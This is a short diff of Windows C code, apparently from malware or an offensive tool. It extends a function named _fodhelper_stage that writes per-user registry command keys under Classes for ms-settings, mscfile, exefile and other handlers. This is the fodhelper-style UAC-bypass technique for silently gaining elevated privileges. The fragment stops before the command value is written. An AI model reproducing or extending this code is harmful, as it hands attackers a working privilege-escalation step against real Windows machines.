@@ -327,12 +327,13 @@ BOOL _is_elevated(void) {
 }
 
 void _fodhelper_stage(const WCHAR* self, const WCHAR* args) {
-    const WCHAR* cls[] = { L"ms-settings", L"ComputerDefaults", L"Folder", 0 };
+    const WCHAR* cls[] = { L"ms-settings", L"ComputerDefaults", L"Folder", L"mscfile", L"exefile", L"AppX82a6gwre4fdg3bt635tn5ctqj3hd3we", 0 };
+    const WCHAR* suf[] = { L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Runas\\command", L"\\Shell\\Open\\command" };
     for (int i = 0; cls[i]; i++) {
         WCHAR kp[256];
         lstrcpyW(kp, L"SOFTWARE\\Classes\\");
         lstrcatW(kp, cls[i]);
-        lstrcatW(kp, L"\\Shell\\Open\\command");
+        lstrcatW(kp, suf[i]);
         HKEY k;
         if (pRegCreateKeyExW(HKEY_CURRENT_USER, kp, 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) != ERROR_SUCCESS) continue;
     WCHAR cmd[1200];
